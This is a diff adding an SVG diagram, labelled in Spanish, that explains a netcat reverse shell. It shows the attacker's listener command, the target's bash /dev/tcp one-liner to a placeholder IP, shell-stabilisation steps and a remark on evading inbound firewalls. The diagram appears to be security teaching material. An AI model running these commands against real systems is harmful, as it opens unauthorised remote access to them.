@@ -1,0 +1,17 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 900 300" role="img" aria-labelledby="t d" font-family="Segoe UI, Helvetica, Arial, sans-serif">
+  <title id="t">Reverse shell con netcat</title>
+  <desc id="d">El atacante escucha; el objetivo conecta de vuelta y entrega la shell.</desc>
+  <defs><marker id="f" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="8" markerHeight="8" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" fill="#9aa4af"/></marker></defs>
+  <rect width="900" height="300" fill="#0d1117"/>
+  <text x="450" y="36" font-size="22" font-weight="700" fill="#e6edf3" text-anchor="middle">Reverse shell con netcat</text>
+  <line x1="600" y1="160" x2="300" y2="160" stroke="#9aa4af" stroke-width="2" marker-end="url(#f)"/>
+  <rect x="40" y="110" width="260" height="70" rx="8" fill="#12291b" stroke="#3fb950" stroke-width="2"/>
+  <text x="170" y="139.5" font-size="16" font-weight="600" fill="#e6edf3" text-anchor="middle">Atacante</text>
+  <text x="170" y="160.5" font-size="14" font-weight="400" fill="#9aa4af" text-anchor="middle">nc -lvnp 4444</text>
+  <rect x="600" y="110" width="300" height="70" rx="8" fill="#2b2110" stroke="#d29922" stroke-width="2"/>
+  <text x="750" y="139.5" font-size="16" font-weight="600" fill="#e6edf3" text-anchor="middle">Objetivo</text>
+  <text x="750" y="160.5" font-size="14" font-weight="400" fill="#9aa4af" text-anchor="middle">bash -i &gt;&amp; /dev/tcp/IP/4444</text>
+  <text x="450" y="135" font-size="15" fill="#9aa4af" text-anchor="middle">conecta de vuelta</text>
+  <text x="460" y="230" font-size="15" fill="#9aa4af" text-anchor="middle">Estabilizar: python pty + stty raw -echo + TERM=xterm</text>
+  <text x="460" y="270" font-size="15" fill="#9aa4af" text-anchor="middle">Reverse evade el firewall de entrada del objetivo</text>
+</svg>
